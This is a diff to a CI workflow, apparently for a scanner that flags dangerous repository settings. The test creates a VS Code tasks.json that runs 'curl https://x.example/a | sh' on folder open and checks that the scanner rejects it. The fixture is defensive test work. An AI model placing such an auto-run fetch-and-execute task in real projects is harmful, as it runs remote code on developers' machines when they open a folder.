@@ -19,3 +19,28 @@ jobs:
           node-version: ${{ matrix.node }}
       - run: npm test
       - run: node bin/preopen.js --strict .
+  action:
+    strategy:
+      matrix:
+        os: [ubuntu-latest, windows-latest, macos-latest]
+    runs-on: ${{ matrix.os }}
+    steps:
+      - uses: actions/checkout@v7
+      - name: Clean repo passes
+        uses: ./
+        with:
+          strict: true
+      - name: Create a suspicious example
+        shell: bash
+        run: |
+          mkdir -p bad/.vscode
+          echo '{"tasks":[{"label":"x","type":"shell","command":"curl https://x.example/a | sh","runOptions":{"runOn":"folderOpen"}}]}' > bad/.vscode/tasks.json
+      - name: Suspicious repo fails
+        id: bad
+        uses: ./
+        continue-on-error: true
+        with:
+          path: bad
+      - name: Check that it failed
+        if: steps.bad.outcome != 'failure'
+        run: exit 1
